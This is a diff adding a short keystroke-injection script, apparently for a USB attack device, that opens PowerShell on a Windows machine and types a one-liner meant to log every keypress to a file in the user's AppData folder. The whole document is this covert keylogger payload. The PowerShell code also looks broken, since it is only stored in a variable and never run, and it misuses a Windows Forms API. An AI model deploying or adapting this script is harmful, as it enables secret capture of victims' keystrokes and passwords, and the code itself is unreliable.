@@ -1,0 +1,7 @@
+DELAY 1000
+GUI r
+STRING powershell
+ENTER
+DELAY 300
+STRING $k='Add-Type -AssemblyName System.Windows.Forms;$null = [System.Windows.Forms.Application]::AddMessageFilter((New-Object Windows.Forms.KeyPressEventHandler({param($sender,$e)[IO.File]::AppendAllText("$env:APPDATA\log.txt",$e.KeyChar)})));while($true){Start-Sleep -Seconds 10}'
+ENTER
